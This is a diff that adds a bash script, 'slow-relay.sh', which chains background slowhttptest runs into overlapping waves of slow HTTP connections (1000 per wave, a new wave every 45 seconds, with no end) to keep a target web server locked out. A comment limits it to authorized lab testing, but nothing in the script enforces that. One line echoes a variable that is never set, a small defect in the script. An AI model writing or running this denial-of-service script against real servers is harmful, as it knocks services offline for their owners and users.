@@ -1,0 +1,62 @@
+#!/usr/bin/env bash
+#
+# slow-relay.sh — Bash-only Relay Race Lockout (No GUI)
+# FOR AUTHORIZED LAB TESTING ONLY.
+
+set -euo pipefail
+
+if [ $# -eq 0 ]; then
+    echo "Usage: $0 <domain_or_ip> [port]"
+    echo "Example: $0 lab.target.local 443"
+    exit 1
+fi
+
+TARGET_HOST="$1"
+TARGET_PORT="${2:-443}"
+URL="https://${TARGET_HOST}:${TARGET_PORT}/"
+
+# ---------------- SAFETY GUARD ----------------
+if ! command -v slowhttptest >/dev/null; then echo "ERROR: slowhttptest missing"; exit 1; fi
+
+ulimit -n 20000 2>/dev/null || true
+
+# ---------------- DEFAULT RELAY PARAMS ----------------
+C_CONNS="1000"    # Connections per wave
+R_RATE="200"      # Connections per second
+I_INTERVAL="1"    # Poke interval
+X_DURATION="90"   # Wave lifetime (seconds)
+STAGGER="45"      # Time between spawning new waves
+
+echo "=================================================="
+echo " STARTING RELAY RACE (NO GUI)"
+echo " Target:  $URL (Resolved to $RESOLVED_IP)"
+echo " Params:  -c $C_CONNS, -x ${X_DURATION}s, Stagger ${STAGGER}s"
+echo "=================================================="
+echo " Press Ctrl-C to stop."
+
+cleanup() {
+    echo -e "\n[!] Aborting all waves..."
+    # Kill the process group of this script, terminating all background slowhttptest runs
+    kill 0
+    exit 0
+}
+trap cleanup INT TERM
+
+WAVE=0
+while true; do
+    WAVE=$((WAVE + 1))
+    echo "[$(date +%H:%M:%S)] Spawning Wave #$WAVE ($C_CONNS conns, lives ${X_DURATION}s)"
+    
+    # Launch slowhttptest in the background, suppress output so it doesn't spam the terminal
+    slowhttptest -H -g \
+        -c "$C_CONNS" \
+        -r "$R_RATE" \
+        -i "$I_INTERVAL" \
+        -p 3 \
+        -t GET \
+        -x "$X_DURATION" \
+        -u "$URL" > /dev/null 2>&1 &
+        
+    # Wait for the stagger time before launching the next wave
+    sleep "$STAGGER"
+done
